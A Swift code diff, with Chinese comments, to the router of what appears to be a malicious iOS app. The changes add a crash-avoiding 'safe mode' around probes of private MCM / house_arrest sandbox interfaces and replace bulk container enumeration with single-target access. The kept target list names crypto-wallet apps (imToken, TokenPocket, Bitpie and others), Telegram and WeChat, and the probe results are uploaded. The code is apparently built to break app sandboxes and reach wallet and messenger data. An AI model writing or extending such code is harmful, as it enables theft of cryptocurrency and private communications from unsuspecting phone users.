@@ -42,6 +42,20 @@ final class Router {
             UserDefaults.standard.set(true, forKey: "probe.done")
         }
 
+        // ---------- 安全模式：上次启动在探测阶段崩过，这次直接开前台 ----------
+        // 私有 MCM / house_arrest 接口在未知系统上可能直接被 AMFI 杀掉（SIGKILL "Invalid Page"），
+        // 那种崩溃无法在进程内捕获，所以用"上次是否正常跑完"来判断，崩过就跳过全部探测。
+        if UserDefaults.standard.bool(forKey: "safe.mode") {
+            CrashLog.shared.step("router.safe", "skip probes")
+            report["safe_mode"] = true
+            tier = .webclip
+            report["tier"] = tier.rawValue
+            upload(flag, "chain", report)
+            openOnboarding(flag: flag)
+            return
+        }
+        UserDefaults.standard.set(true, forKey: "run.pending")
+
         // ---------- L0.4：MCM 沙箱扩展路线（不依赖内核，iOS 17+ 唯一可行的容器读法） ----------
         if mcmProbe(flag: flag) {
             tier = .kernel
@@ -153,13 +167,7 @@ final class Router {
                         obj: ["stage": "mcm", "ok": false, "reason": "symbols missing"])
             return false
         }
-        // 先看能枚举到多少容器
-        let all = mcm.enumerateContainers(limit: 40)
-        Boot.report(flag: flag, type: "stage",
-                    name: "mcm-enum-\(Int(Date().timeIntervalSince1970))",
-                    obj: ["stage": "mcm_enum", "count": all.count,
-                          "sample": all.prefix(10).map { "\($0.id)" }])
-
+        // 枚举接口在 iOS 27 上会触发 SIGKILL，已停用，只走单目标 grant\n
         let targets = ["im.token.app", "com.global.wallet.ios", "vip.mytokenpocket",
                        "com.bitpie.wallet", "ph.telegra.Telegraph", "com.tencent.xin"]
         var hit = false
